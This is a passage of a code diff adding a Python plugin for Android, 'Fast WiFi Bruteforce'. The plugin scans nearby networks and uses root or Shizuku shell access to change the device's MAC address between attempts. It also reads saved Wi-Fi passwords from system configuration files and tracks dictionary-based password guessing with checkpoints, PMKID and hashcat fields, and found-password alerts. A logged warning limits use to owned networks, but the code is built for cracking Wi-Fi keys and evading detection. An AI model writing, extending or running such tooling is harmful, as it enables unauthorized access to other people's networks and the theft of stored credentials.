+            random.randint(0, 255), random.randint(0, 255),
+            random.randint(0, 255))
+
+    def _spoof_mac(self):
+        if not (self._use_mac_spoof and self._root_available):
+            return True
+        mac = self._rand_mac()
+        try:
+            self.root("ip link set {} down".format(self._wpa_iface))
+            self.root("ip link set {} address {}".format(
+                self._wpa_iface, mac))
+            self.root("ip link set {} up".format(self._wpa_iface))
+            self._log("info", "MAC изменён: " + mac)
+            return True
+        except Exception as exc:
+            self._log("warning", "spoof mac: " + str(exc)[:150])
+            return False
+
+    # ═══════════ SAVED WIFI ═══════════
+
+    def _read_saved_wifi(self):
+        if not self._root_available:
+            return []
+        out = []
+        for path in self.WIFI_CONFIG_PATHS:
+            try:
+                raw = self.root("cat {} 2>/dev/null".format(self._shq(path)))
+                if isinstance(raw, dict):
+                    text = str(raw.get("out") or raw.get("stdout") or "")
+                else:
+                    text = str(raw or "")
+                if not text.strip():
+                    continue
+                if path.endswith(".xml"):
+                    parsed = self._parse_wifi_xml(text)
+                else:
+                    parsed = self._parse_wpa_conf(text)
+                if parsed:
+                    out.extend(parsed)
+                    self._log("info",
+                              "Сохранённые Wi-Fi: {} из {}".format(
+                                  len(parsed), path))
+                    break
+            except Exception as exc:
+                self._log("warning", "read saved: " + str(exc)[:150])
+        return out
+
+    @staticmethod
+    def _parse_wifi_xml(text):
+        out = []
+        try:
+            root = ET.fromstring(text)
+        except Exception:
+            return out
+
+        def decode_b64(s):
+            try:
+                # Если есть "=" в конце или длинная строка — похоже на base64
+                if len(s) > 3 and (s.endswith("=") or len(s) % 4 == 0):
+                    return base64.b64decode(s).decode("utf-8", errors="replace")
+            except Exception:
+                pass
+            return s
+
+        for net in root.iter():
+            if not net.tag.endswith("WifiConfiguration"):
+                continue
+            ssid = ""
+            psk = ""
+            bssid = ""
+            for child in net:
+                if child.tag.endswith("string"):
+                    name = child.get("name")
+                    if name == "SSID" and child.text:
+                        ssid = decode_b64(child.text)
+                    elif name == "PreSharedKey" and child.text:
+                        psk = decode_b64(child.text)
+                    elif name == "BSSID" and child.text:
+                        bssid = child.text
+            if ssid and psk:
+                out.append({"ssid": ssid, "psk": psk,
+                            "bssid": bssid, "key_mgmt": ""})
+        return out
+
+    @staticmethod
+    def _parse_wpa_conf(text):
+        out = []
+        cur = {}
+        for line in text.splitlines():
+            line = line.strip()
+            if not line:
+                continue
+            if line.startswith("network={"):
+                cur = {}
+                continue
+            if line == "}":
+                if cur.get("ssid") and cur.get("psk"):
+                    out.append({
+                        "ssid": cur["ssid"], "psk": cur["psk"],
+                        "bssid": cur.get("bssid", ""),
+                        "key_mgmt": cur.get("key_mgmt", ""),
+                    })
+                cur = {}
+                continue
+            if "=" in line:
+                k, v = line.split("=", 1)
+                cur[k.strip()] = v.strip().strip('"')
+        return out
+
+    def _refresh_saved_wifi(self):
+        try:
+            items = self._read_saved_wifi()
+            with self._saved_wifi_lock:
+                self._saved_wifi = items
+            self._show_saved_psk = {}
+            self._toast("Сохранённых Wi-Fi: {}".format(len(items)))
+        except Exception as exc:
+            self._log("error", "refresh saved: " + str(exc)[:200])
+            self._toast("Ошибка чтения")
+
+    def _toggle_saved_psk(self, ssid):
+        if ssid in self._show_saved_psk:
+            del self._show_saved_psk[ssid]
+        else:
+            self._show_saved_psk[ssid] = True
+        self._refresh(force=True)
+
+    # ═══════════ ЛОГИ ═══════════
+
+    def _log(self, level, message):
+        text = self._text(message).replace("\x00", "")[:700]
+        stamp = time.strftime("%H:%M:%S")
+        with self._log_lock:
+            self._logs.append((level, stamp, text))
+            self._logs = self._logs[-self.MAX_LOGS:]
+
+    def _toast(self, message):
+        try:
+            if self._ready:
+                self.toast(self._text(message))
+        except Exception:
+            pass
+
+    def _refresh(self, force=False):
+        if not self._ready:
+            return
+        try:
+            now = time.monotonic()
+            with self._ui_lock:
+                if not force:
+                    if (now - self._last_ui_refresh) < (self.UI_THROTTLE_MS / 1000.0):
+                        return
+                self._last_ui_refresh = now
+            self.refresh()
+        except Exception:
+            if not self._refresh_warning:
+                self._refresh_warning = True
+                self._log("warning",
+                          "Автообновление UI недоступно. Нажмите «Обновить».")
+
+    def _bind(self, callback, *bound_args):
+        def invoke(*args, **kwargs):
+            if not self._ready:
+                return None
+            try:
+                return callback(*bound_args)
+            except Exception as exc:
+                self._log("error", str(exc)[:240])
+                self._toast("Ошибка. Подробности в журнале.")
+            finally:
+                self._refresh(force=True)
+            return None
+        return invoke
+
+    def _value(self, callback, refresh=False):
+        def invoke(value=None, *args, **kwargs):
+            if not self._ready:
+                return None
+            try:
+                return callback(value)
+            except Exception as exc:
+                self._log("error", str(exc)[:240])
+            finally:
+                if refresh:
+                    self._refresh(force=True)
+            return None
+        return invoke
+
+    def _go(self, page):
+        self._page = page
+        self._last_ui_refresh = 0.0
+
+    def _save(self):
+        try:
+            self.set_setting(self.STATE_KEY, {
+                "network": dict(self._network),
+                "folder": self._folder,
+                "dicts": [{"path": p} for p in self._dicts],
+                "enabled": list(self._enabled_dicts),
+                "settle": self._settle,
+                "use_ssid_gen": bool(self._use_ssid_gen),
+                "use_vendor_gen": bool(self._use_vendor_gen),
+                "use_ru_gen": bool(self._use_ru_gen),
+                "use_morph": bool(self._use_morph),
+                "adaptive": bool(self._use_adaptive_settle),
+                "resume": bool(self._resume_enabled),
+                "notify": bool(self._notify_on_found),
+                "mac_spoof": bool(self._use_mac_spoof),
+                "spoof_every": int(self._spoof_every),
+            })
+        except Exception as exc:
+            self._log("warning",
+                      "Не удалось сохранить настройки: " + str(exc)[:180])
+
+    # ═══════════ CHECKPOINT ═══════════
+
+    def _dict_fingerprint(self):
+        try:
+            parts = sorted(self._enabled_dicts)
+            if self._use_ssid_gen:
+                parts.append("__gen_ssid__")
+            if self._use_vendor_gen:
+                parts.append("__gen_vendor__")
+            if self._use_ru_gen:
+                parts.append("__gen_ru__")
+            if self._use_morph:
+                parts.append("__gen_morph__")
+            joined = "|".join(parts)
+            return hashlib.sha256(joined.encode("utf-8")).hexdigest()[:16]
+        except Exception:
+            return ""
+
+    def _save_checkpoint(self):
+        if self._checked <= 0:
+            return
+        try:
+            self.set_setting(self.CHECKPOINT_KEY, {
+                "ssid": self._network.get("ssid", ""),
+                "bssid": self._network.get("bssid", ""),
+                "security": self._network.get("security", ""),
+                "checked": int(self._checked),
+                "total": int(self._total),
+                "dict_fp": self._dict_fingerprint(),
+                "ts": time.time(),
+            })
+        except Exception:
+            pass
+
+    def _load_checkpoint(self):
+        try:
+            data = self.get_setting(self.CHECKPOINT_KEY, {})
+            if isinstance(data, str):
+                try:
+                    data = json.loads(data)
+                except Exception:
+                    return {}
+            if not isinstance(data, dict):
+                return {}
+            return data
+        except Exception:
+            return {}
+
+    def _checkpoint_summary(self):
+        try:
+            cp = self._load_checkpoint()
+            if not cp or not cp.get("ssid"):
+                return ""
+            ssid = cp.get("ssid", "")
+            checked = int(cp.get("checked", 0))
+            total = int(cp.get("total", 0))
+            ts = float(cp.get("ts", 0))
+            if ssid != self._network.get("ssid", ""):
+                return ""
+            if cp.get("dict_fp") != self._dict_fingerprint():
+                return ""
+            when = ""
+            try:
+                delta = max(0, time.time() - ts)
+                if delta < 60:
+                    when = "{} с назад".format(int(delta))
+                elif delta < 3600:
+                    when = "{} мин назад".format(int(delta // 60))
+                elif delta < 86400:
+                    when = "{} ч назад".format(int(delta // 3600))
+                else:
+                    when = "{} дн назад".format(int(delta // 86400))
+            except Exception:
+                pass
+            if total:
+                return "💾 {} · #{} из {} · {}".format(ssid, checked, total, when)
+            return "💾 {} · #{} · {}".format(ssid, checked, when)
+        except Exception:
+            return ""
+
+    def _clear_checkpoint(self):
+        try:
+            self.set_setting(self.CHECKPOINT_KEY, {})
+            self._resume_from = 0
+        except Exception:
+            pass
+        self._toast("Чекпоинт сброшен")
+        self._log("info", "Чекпоинт сброшен пользователем")
+
+    # ═══════════ NOTIFY ═══════════
+
+    def _notify_found(self, ssid, password):
+        if not self._notify_on_found:
+            return
+        try:
+            android = self.api.getAndroid()
+            android.notifyShow(
+                "WiFi Audit: пароль найден",
+                "Сеть: {}. Откройте плагин для просмотра.".format(ssid))
+        except Exception as exc:
+            self._log("warning", "notify: " + str(exc)[:120])
+        try:
+            android = self.api.getAndroid()
+            android.vibratePattern([300, 100, 300, 100, 600])
+        except Exception:
+            pass
+
+    # ═══════════ RSSI ═══════════
+
+    def _start_rssi_sampler(self):
+        if self._rssi_thread is not None and self._rssi_thread.is_alive():
+            return
+        self._rssi_stop = threading.Event()
+
+        def loop():
+            while not self._rssi_stop.wait(self.RSSI_SAMPLE_INTERVAL):
+                try:
+                    if not self._ready:
+                        continue
+                    if not self._network.get("bssid"):
+                        continue
+                    self._sample_rssi_once()
+                except Exception:
+                    pass
+
+        try:
+            self._rssi_thread = threading.Thread(target=loop, daemon=True)
+            self._rssi_thread.start()
+        except Exception:
+            self._rssi_thread = None
+
+    def _stop_rssi_sampler(self):
+        try:
+            if self._rssi_stop is not None:
+                self._rssi_stop.set()
+        except Exception:
+            pass
+        self._rssi_thread = None
+
+    def _sample_rssi_once(self):
+        bssid = self._network.get("bssid", "")
+        if not bssid:
+            return
+        rssi = None
+
+        if self._shell_mode in ("shizuku", "root"):
+            try:
+                got = self._shell_lock.acquire(timeout=0.1)
+                if not got:
+                    return
+                try:
+                    if self._shell_mode == "shizuku":
+                        raw = self.shizuku("cmd wifi list-scan-results")
+                    else:
+                        raw = self.root("cmd wifi list-scan-results")
+                finally:
+                    try:
+                        self._shell_lock.release()
+                    except Exception:
+                        pass
+                text = ""
+                if isinstance(raw, dict):
+                    for k in ("out", "stdout", "output"):
+                        if raw.get(k):
+                            text = str(raw[k])
+                            break
+                elif raw is not None:
+                    text = str(raw)
+                for line in text.splitlines():
+                    item = self._parse_scan_line(line)
+                    if item and item["bssid"] == bssid.lower():
+                        rssi = item["rssi"]
+                        break
+            except Exception:
+                pass
+
+        if rssi is None:
+            try:
+                dev = self.api.getDevice()
+                raw = dev.wifiScanResultsJson()
+                if isinstance(raw, bytes):
+                    raw = raw.decode("utf-8", errors="replace")
+                if isinstance(raw, str):
+                    try:
+                        data = json.loads(raw)
+                    except Exception:
+                        data = []
+                else:
+                    data = raw or []
+                if isinstance(data, list):
+                    for item in data:
+                        if not isinstance(item, dict):
+                            continue
+                        b = (item.get("BSSID")
+                             or item.get("bssid") or "").lower()
+                        if b == bssid.lower():
+                            try:
+                                rssi = int(item.get("level")
+                                           or item.get("RSSI")
+                                           or item.get("rssi") or -100)
+                            except Exception:
+                                rssi = -100
+                            break
+            except Exception:
+                pass
+
+        if rssi is not None:
+            now = time.time()
+            with self._rssi_lock:
+                self._rssi_samples.append((now, int(rssi)))
+                if len(self._rssi_samples) > self.MAX_RSSI_SAMPLES:
+                    del self._rssi_samples[:-self.MAX_RSSI_SAMPLES]
+
+    # ═══════════ LIFECYCLE ═══════════
+
+    def on_plugin_load(self):
+        if self._init_error:
+            raise RuntimeError(self._init_error)
+        if self._thread is not None and self._thread.is_alive():
+            raise RuntimeError("Предыдущая операция ещё завершается")
+
+        self._self_test_parser()
+
+        self._stop.clear()
+        self._busy = False
+        self._running = False
+        self._scanning = False
+        self._consent = False
+        self._copy_flash = 0
+        self._finished = False
+        self._last_connect_reply = ""
+        with self._recent_lock:
+            self._recent = []
+        self._password_pool = []
+        self._manual_password = ""
+        self._manual_result = ""
+        self._manual_busy = False
+        self._shell_mode = "unknown"
+        self._uid = ""
+        self._shell_checked_with_api = False
+        self._root_available = False
+        self._wpa_cli_available = False
+        self._wpa_cli_path = ""
+        self._wpa_ctrl_dir = ""
+        self._wpa_net_id = ""
+        self._hashcat_path = ""
+        self._pmkid_hash = ""
+        self._pmkid_ssid = ""
+        self._pmkid_bssid = ""
+        self._pmkid_hex = ""
+        self._saved_wifi = []
+        self._show_saved_psk = {}
+        self._settle_samples = deque(maxlen=30)
+        with self._rssi_lock:
+            self._rssi_samples = []
+        self._show_help = False
+
+        saved = self.get_setting(self.STATE_KEY, {})
+        if isinstance(saved, str):
+            try:
+                saved = json.loads(saved)
+            except Exception:
+                saved = {}
+        if not isinstance(saved, dict):
+            saved = {}
+
+        network = saved.get("network")
+        self._network = (
+            dict(network) if isinstance(network, dict)
+            and isinstance(network.get("ssid"), str) else {}
+        )
+        if self._network.get("ssid"):
+            try:
+                self._network["ssid"] = str(self._network["ssid"]).strip()
+            except Exception:
+                pass
+
+        try:
+            self._folder = self._path(saved.get("folder", "/sdcard/Download"))
+        except Exception:
+            self._folder = "/sdcard/Download"
+
+        try:
+            self._settle = max(self.MIN_SETTLE,
+                               min(self.MAX_SETTLE,
+                                   float(saved.get("settle",
+                                                   self.DEFAULT_SETTLE))))
+        except Exception:
+            self._settle = self.DEFAULT_SETTLE
+
+        self._use_ssid_gen = bool(saved.get("use_ssid_gen", False))
+        self._use_vendor_gen = bool(saved.get("use_vendor_gen", False))
+        self._use_ru_gen = bool(saved.get("use_ru_gen", False))
+        self._use_morph = bool(saved.get("use_morph", False))
+        self._use_adaptive_settle = bool(saved.get("adaptive", False))
+        self._resume_enabled = bool(saved.get("resume", True))
+        self._notify_on_found = bool(saved.get("notify", True))
+        self._use_mac_spoof = bool(saved.get("mac_spoof", False))
+        try:
+            self._spoof_every = max(5, min(50, int(saved.get("spoof_every", 10))))
+        except Exception:
+            self._spoof_every = 10
+
+        self._dicts = {}
+        records = saved.get("dicts", [])
+        if isinstance(records, list):
+            for record in records[:self.MAX_DICTS]:
+                if not isinstance(record, dict) or not record.get("path"):
+                    continue
+                try:
+                    path = self._path(record["path"])
+                except Exception:
+                    continue
+                self._dicts[path] = {
+                    "path": path,
+                    "name": os.path.basename(path),
+                    "count": None,
+                    "valid": None,
+                }
+
+        enabled = saved.get("enabled", [])
+        self._enabled_dicts = []
+        if isinstance(enabled, list):
+            for path in enabled:
+                if (isinstance(path, str) and path in self._dicts
+                        and path not in self._enabled_dicts):
+                    self._enabled_dicts.append(path)
+
+        try:
+            found = self.get_setting(self.FOUND_KEY, {})
+            if isinstance(found, str):
+                try:
+                    found = json.loads(found)
+                except Exception:
+                    found = {}
+            if (isinstance(found, dict)
+                    and found.get("password")
+                    and found.get("ssid") == self._network.get("ssid", "")):
+                self._found_password = str(found["password"])
+                self._reveal = False
+        except Exception:
+            pass
+
+        self.add_module(
+            title="Fast WiFi Bruteforce",
+            description="Сети · словари · разрешённый аудит",
+            icon="rounded:wifi_password",
+            screen="main",
+            section="PLUGINS"
+        )
+
+        self._ready = True
+
+        try:
+            self._detect_shell_mode()
+        except Exception as exc:
+            self._log("warning", "shell detect: " + str(exc)[:150])
+
+        try:
+            self._detect_root()
+            if self._root_available:
+                self._find_wpa_cli()
+                self._find_hashcat()
+                self._detect_wpa_ctrl()
+                self._log("success", "Root доступен")
+                self._log("info", "wpa_cli: " + (self._wpa_cli_path or "нет"))
+                self._log("info", "hashcat: " + (self._hashcat_path or "нет"))
+                self._log("info", "wpa_ctrl: " + (self._wpa_ctrl_dir or "нет"))
+            else:
+                self._log("info", "Root не обнаружен")
+        except Exception as exc:
+            self._log("warning", "root detect: " + str(exc)[:150])
+
+        try:
+            self._start_rssi_sampler()
+        except Exception:
+            pass
+
+        self._log("info", "Fast WiFi Bruteforce {} загружен".format(__version__))
+        self._log_mode_summary()
+        self._log("warning",
+                  "Проверяйте только собственные сети "
+                  "или сети с разрешения владельца.")
+
+    def _log_mode_summary(self):
+        try:
+            if self._root_available and self._wpa_cli_available:
+                self._log("success",
+                          "Режим: ROOT · wpa_cli + MAC + PMKID + saved")
+            elif self._root_available:
+                self._log("success", "Режим: ROOT (без wpa_cli)")
+            elif self._shell_mode == "shizuku":
+                self._log("success",
+                          "Режим: SHIZUKU · UID " + (self._uid or "?"))
+            else:
+                self._log("warning",
+                          "Режим: только просмотр (нет root/Shizuku)")
+        except Exception:
+            pass
+
+    def on_plugin_unload(self):
+        self._ready = False
+        self._running = False
+        self._stop.set()
+        try:
+            self._stop_rssi_sampler()
+        except Exception:
+            pass
+        try:
+            self._save()
+        except Exception:
+            pass
+        self._found_password = ""
+        self._reveal = False
+        self._password_pool = []
+        with self._recent_lock:
+            self._recent = []
+
+    def _detect_shell_mode(self):
+        try:
+            uid = self._try_shell_uid("shizuku")
+            if uid in ("2000", "0"):
+                self._shell_mode = "shizuku"
+                self._uid = uid
+                return
+        except Exception:
+            pass
+
+        api = getattr(self, "api", None)
+        if api is not None:
+            try:
+                dev = api.getDevice()
+            except Exception:
+                dev = None
+            if dev is not None:
+                avail = self._call_or_prop(dev, "shizukuAvailable")
+                perm = self._call_or_prop(dev, "shizukuHasPermission")
+                self._log("info",
+                          "Shizuku: available={}, permission={}".format(
+                              avail, perm))
+
+        try:
+            uid = self._try_shell_uid("root")
+            if uid == "0":
+                self._shell_mode = "root"
+                self._uid = "0"
+                return
+        except Exception:
+            pass
+
+        self._shell_mode = "none"
+        self._uid = ""
+
+    def _launch(self, job, kind="io"):
+        if not self._ready:
+            return
+        if self._busy or (self._thread is not None and self._thread.is_alive()):
+            self._toast("Дождитесь завершения текущей операции")
+            return
+
+        self._stop.clear()
+        self._busy = True
+        self._running = kind == "audit"
+        self._scanning = kind == "scan"
+
+        def worker():
+            try:
+                if self._ready:
+                    job()
+            except Exception as exc:
+                if not self._stop.is_set():
+                    self._outcome = "Ошибка: " + str(exc)[:160]
+                    self._log("error", "worker: " + str(exc)[:240])
+            finally:
+                self._running = False
+                self._scanning = False
+                self._busy = False
+                self._refresh(force=True)
+
+        try:
+            self._thread = threading.Thread(target=worker, daemon=True)
+            self._thread.start()
+        except Exception:
+            self._busy = False
+            self._running = False
+            self._scanning = False
+            raise
+
+        self._refresh(force=True)
+
+    def _shell(self, command, sensitive=False, allow_failure=False,
+               hide_command_only=False):
+        if not self._ready or self._stop.is_set():
+            raise RuntimeError("Операция отменена")
+        if self._shell_mode == "none":
+            raise RuntimeError("Нет Shizuku или root — shell недоступен")
+
+        hide_cmd = sensitive or hide_command_only
+        self._log("info",
+                  "$ [команда скрыта]" if hide_cmd else "$ " + command)
+
+        try:
+            with self._shell_lock:
+                if self._stop.is_set():
+                    raise RuntimeError("Операция отменена")
+                if self._shell_mode == "shizuku":
+                    result = self.shizuku(command)
+                elif self._shell_mode == "root":
+                    result = self.root(command)
+                else:
+                    raise RuntimeError("Нет доступного shell")
+
+            if result is None:
+                raise RuntimeError("shell вернул None")
+
+            if isinstance(result, bytes):
+                result = self._text(result)
+
+            if isinstance(result, str) and result.lstrip().startswith("{"):
+                try:
+                    decoded = json.loads(result)
+                    if isinstance(decoded, dict):
+                        result = decoded
+                except (ValueError, TypeError):
+                    pass
+
+            stderr = ""
+            if isinstance(result, dict):
+                stdout = ""
+                for key in ("out", "stdout", "output"):
+                    if result.get(key) is not None:
+                        stdout = self._text(result[key])
+                        break
+                stderr = self._text(
+                    result.get("err") if result.get("err") is not None
+                    else result.get("stderr"))
+                failed = result.get("ok") is False
+                code = None
+                for key in ("code", "exitCode", "exit_code", "returncode"):
+                    if result.get(key) is not None:
+                        code = result[key]
+                        break
+                if code is not None:
+                    try:
+                        failed = failed or int(code) != 0
+                    except (ValueError, TypeError):
+                        pass
+                if failed and not allow_failure:
+                    raise RuntimeError((stderr or stdout or "Ошибка shell")[:240])
+            else:
+                stdout = self._text(result)
+
+            combined = stdout + "\n" + stderr
+            if self.SHELL_HARD_ERROR.search(combined) and not allow_failure:
+                raise RuntimeError((stderr or stdout or "Ошибка shell")[:240])
+
+            preview = (stdout or stderr).strip()
+            if preview:
+                self._log("info",
+                          "Ответ: " + preview.replace("\n", " ⏎ ")[:300])
+            else:
+                self._log("info", "Пустой ответ")
+
+            return stdout
+
+        except Exception:
+            raise
+
+    def _require_shell(self):
+        if self._shell_mode == "none":
+            raise RuntimeError("Shizuku или root не найдены.")
+        if self._shell_mode == "unknown":
+            self._detect_shell_mode()
+            if self._shell_mode == "none":
+                raise RuntimeError("Shizuku или root не найдены.")
+        if not self._uid:
+            try:
+                self._uid = self._try_shell_uid(self._shell_mode)
+            except Exception:
+                self._uid = ""
+
+    def _diagnose(self):
+        self._detect_shell_mode()
+        self._detect_root()
+        if self._root_available:
+            self._find_wpa_cli()
+            self._find_hashcat()
+            self._detect_wpa_ctrl()
+        self._log("info", "Режим shell: " + self._shell_mode)
+        self._log("info", "Root: " + ("да" if self._root_available else "нет"))
+        self._log("info", "wpa_cli: " + (self._wpa_cli_path or "нет"))
+        self._log("info", "hashcat: " + (self._hashcat_path or "нет"))
+        self._log("info", "wpa_ctrl: " + (self._wpa_ctrl_dir or "нет"))
+
+        if self._shell_mode == "none":
+            self._outcome = "Диагностика: только просмотр"
+            return
+
+        try:
+            self._require_shell()
+            help_text = self._shell("cmd wifi help", allow_failure=True)
+            has_connect = "connect-network" in help_text
+            has_wpa2 = "wpa2" in (help_text or "").lower()
+            has_wpa3 = "wpa3" in (help_text or "").lower()
+            has_wep = "wep" in (help_text or "").lower()
+            self._cmd_ok = has_connect
+
+            extras = []
+            if has_wpa2:
+                extras.append("WPA2")
+            if has_wpa3:
+                extras.append("WPA3")
+            if has_wep:
+                extras.append("WEP")
+
+            if not has_connect:
+                self._log("error", "connect-network не найдена")
+            else:
+                self._log("success",
+                          "connect-network OK · " + ", ".join(extras))
+
+            probe = self._shell("cmd wifi connect-network 2>&1",
+                                allow_failure=True)
+            first_line = (probe or "").strip().splitlines()
+            first_line = first_line[0][:200] if first_line else "(пусто)"
+            self._log("info", "probe: " + first_line)
+
+            self._shell("cmd wifi status", allow_failure=True)
+            self._outcome = ("Диагностика: OK · режим " + self._shell_mode
+                             + (" + root" if self._root_available else "")
+                             if self._cmd_ok
+                             else "Диагностика: ограничено")
+        except Exception as exc:
+            self._log("error", "diagnose: " + str(exc)[:200])
+            self._outcome = "Диагностика: ошибка"
+
+    def _stop_work(self):
+        if not self._busy:
+            return
+        self._running = False
+        self._stop.set()
+        try:
+            if self._checked > 0:
+                self._save_checkpoint()
+        except Exception:
+            pass
+        self._outcome = "Остановка…"
+        self._log("warning", "Запрошена остановка; чекпоинт сохранён")
+
+    def _toggle_help(self):
+        self._show_help = not self._show_help
+        self._refresh(force=True)
+
+    # ═══════════ СКАНИРОВАНИЕ ═══════════
+
+    @staticmethod
+    def _security(flags):
+        flags = (flags or "").upper()
+        if not flags:
+            return "unknown"
+        if any(tag in flags for tag in ("EAP", "802.1X", "IEEE8021X")):
+            return "eap"
+        if "SAE" in flags:
+            return "sae"
+        if "PSK" in flags and ("WPA2" in flags or "RSN" in flags):
+            return "psk"
+        if "WEP" in flags:
+            return "wep"
+        if any(tag in flags for tag in
+               ("WPA", "RSN", "OWE", "PSK", "DPP", "?")):
+            return "other"
+        return "open" if "[ESS]" in flags else "unknown"
+
+    @staticmethod
+    def _band(frequency):
+        if 2400 <= frequency < 2500:
+            return "2.4 ГГц"
+        if 4900 <= frequency < 5925:
+            return "5 ГГц"
+        if 5925 <= frequency <= 7125:
+            return "6 ГГц"
+        return "{} МГц".format(frequency)
+
+    @staticmethod
+    def _signal(rssi):
+        if rssi >= -55:
+            return "▂▄▆█  Отличный"
+        if rssi >= -67:
+            return "▂▄▆░  Хороший"
+        if rssi >= -75:
+            return "▂▄░░  Средний"
+        return "▂░░░  Слабый"
+
+    @classmethod
+    def _parse_scan_line(cls, line):
+        match = cls.SCAN_PREFIX.match(line)
+        if not match:
+            return None
+        tail = match.group("tail")
+        ssid = ""
+        flags = ""
+        if (len(tail) >= 33 and tail[32].isspace()
+                and tail[33:].lstrip().startswith("[")):
+            ssid = tail[:32].strip()
+            flags = tail[33:].strip()
+        else:
+            flag_match = cls.FLAGS_SUFFIX.search(tail)
+            if flag_match:
+                ssid = tail[:flag_match.start()].strip()
+                flags = flag_match.group("flags").strip()
+            else:
+                ssid = tail.strip()
+        frequency = int(match.group("frequency"))
+        rssi = int(match.group("rssi"))
+        if not 0 < frequency < 100000 or not -127 <= rssi <= 0:
+            return None
+        return {
+            "ssid": ssid,
+            "bssid": match.group("bssid").lower(),
+            "frequency": frequency,
+            "rssi": rssi,
+            "age": match.group("age"),
+            "flags": flags,
+            "security": cls._security(flags),
+        }
+
+    @classmethod
+    def _self_test_parser(cls):
+        cases = [
+            ("aa:bb:cc:dd:ee:01 2412 -48 0.125 Home WiFi [WPA2-PSK-CCMP][ESS]",
+             "Home WiFi", -48, "psk"),
+            ("aa:bb:cc:dd:ee:02 5180 -61(0:-62/1:-60) 1.250 Office [RSN-PSK-CCMP][ESS]",
+             "Office", -61, "psk"),
+            ("aa:bb:cc:dd:ee:03 2462 -72(0: -73) ___?___ Guest [ESS]",
+             "Guest", -72, "open"),
+            ("aa:bb:cc:dd:ee:04 5975 -54 0.010 "
+             + "{:<32} {}".format("WiFi [Home]", "[RSN-SAE-CCMP][ESS]"),
+             "WiFi [Home]", -54, "sae"),
+            ("0c:80:63:4e:70:a4 5180 -42(0:-44/1:-46) 3.391    "
+             + "{:<32} {}".format("Xiaomi_59A9", "[WPA2-PSK-CCMP-128][ESS]"),
+             "Xiaomi_59A9", -42, "psk"),
+        ]
+        for line, ssid, rssi, security in cases:
+            parsed = cls._parse_scan_line(line)
+            if (parsed is None or parsed["ssid"] != ssid
+                    or parsed["rssi"] != rssi
+                    or parsed["security"] != security):
+                raise RuntimeError(
+                    "Внутренняя проверка парсера не пройдена: '{}' → {}".format(
+                        ssid, parsed))
+
+    def _scan_via_api(self):
+        try:
+            dev = self.api.getDevice()
+            raw = dev.wifiScanResultsJson()
+            if raw is None:
+                return []
+            if isinstance(raw, bytes):
+                raw = raw.decode("utf-8", errors="replace")
+            if isinstance(raw, str):
+                try:
+                    data = json.loads(raw)
+                except Exception:
+                    return []
+            else:
+                data = raw
+            if not isinstance(data, list):
+                return []
+            records = {}
+            for item in data:
+                if not isinstance(item, dict):
+                    continue
+                bssid = (item.get("BSSID") or item.get("bssid") or "").lower()
+                if not bssid:
+                    continue
+                ssid = (item.get("SSID") or item.get("ssid") or "").strip()
+                try:
+                    rssi = int(item.get("level") or item.get("RSSI")
+                               or item.get("rssi") or -100)
+                except (ValueError, TypeError):
+                    rssi = -100
+                try:
+                    freq = int(item.get("frequency") or 0)
+                except (ValueError, TypeError):
+                    freq = 0
+                caps = str(item.get("capabilities") or "")
+                records[bssid] = {
+                    "ssid": ssid, "bssid": bssid,
+                    "frequency": freq, "rssi": rssi,
+                    "age": "0", "flags": caps,
+                    "security": self._security(caps),
+                }
+            return list(records.values())
+        except Exception as exc:
+            self._log("warning", "wifiScanResultsJson: " + str(exc)[:180])
+            return []
+
+    def _begin_scan(self):
+        if self._busy:
+            self._toast("Сначала завершите текущую операцию")
+            return
+        self._page = "networks"
+        self._launch(self._scan, "scan")
+
+    def _scan(self):
+        self._outcome = "Сканирование Wi-Fi…"
+        self._scan_attempted = True
+        networks = []
+        
+        # Очищаем старые данные перед новым сканом
+        self._scan_raw = ""
+        self._scan_time = ""
+        self._scan_source = ""
+
+        if self._shell_mode in ("shizuku", "root"):
+            self._scan_source = "shell"
+            try:
+                self._require_shell()
+                try:
+                    self._shell("cmd wifi start-scan", allow_failure=True)
+                except Exception:
+                    pass
+                if self._stop.wait(2.0):
+                    self._outcome = "Сканирование остановлено"
+                    return
+                output = self._shell("cmd wifi list-scan-results",
+                                     allow_failure=True)
+                if self._stop.is_set():
+                    return
+                self._scan_raw = output[:50000]
+                records = {}
+                unmatched = 0
+                for line in output.splitlines():
+                    if self._stop.is_set():
+                        self._outcome = "Сканирование остановлено"
+                        return
+                    item = self._parse_scan_line(line)
+                    if item is None:
+                        if self.MAC_PREFIX.match(line):
+                            unmatched += 1
+                        continue
+                    records[item["bssid"]] = item
+                networks = list(records.values())
+                self._scan_unparsed = unmatched
+            except Exception as exc:
+                self._log("warning", "shell scan: " + str(exc)[:180])
+                networks = []
+
+        if not networks:
+            self._scan_source = "api"
+            self._log("info", "Скан через API…")
+            try:
+                dev = self.api.getDevice()
+                try:
+                    dev.wifiStartScan()
+                except Exception:
+                    pass
+                if self._stop.wait(2.0):
+                    self._outcome = "Сканирование остановлено"
+                    return
+            except Exception:
+                pass
+            networks = self._scan_via_api()
+            self._scan_unparsed = 0
+            if not self._scan_raw:
+                self._scan_raw = "(скан через API, без shell)"
+
+        if self._stop.is_set():
+            self._outcome = "Сканирование остановлено"
+            return
+
+        networks.sort(key=lambda x: x["rssi"], reverse=True)
+        self._networks = networks[:self.MAX_RESULTS]
+        self._scan_time = time.strftime("%H:%M:%S")
+        self._outcome = "Найдено сетей: {}".format(len(networks))
+
+        self._log("success" if networks else "warning",
+                  "{}. Источник: {}.".format(self._outcome, self._scan_source))
+        if networks:
+            self._toast("Сети найдены.")
+        self._refresh(force=True)
+
+    def _select_network(self, network):
+        if self._busy:
+            self._toast("Выбор после завершения операции")
+            return
+        if not network.get("ssid"):
+            self._toast("У скрытой сети нет SSID")
+            return
+        clean = dict(network)
+        try:
+            clean["ssid"] = str(clean["ssid"]).strip()
+        except Exception:
+            pass
+        self._network = clean
+        self._target_sec = self._sec_for_connect(clean.get("security", ""))
+        self._found_password = ""
+        self._reveal = False
+        self._consent = False
+        self._checked = 0
+        self._total = 0
+        self._speed = 0.0
+        self._eta = 0.0
+        self._finished = False
+        self._pmkid_hash = ""
+        self._pmkid_ssid = ""
+        self._pmkid_bssid = ""
+        self._pmkid_hex = ""
+        with self._rssi_lock:
+            self._rssi_samples = []
+        self._outcome = "Сеть выбрана: " + clean["ssid"]
+        self._save()
+        self._toast("Выбрано: " + clean["ssid"])
+        self._page = "main"
+
+    @staticmethod
+    def _sec_for_connect(security):
+        if security == "sae":
+            return "wpa3"
+        if security == "wep":
+            return "wep"
+        return "wpa2"
+
+    def _set_filter(self, value):
+        self._network_filter = self._text(value)[:100]
+
+    def _toggle_raw(self):
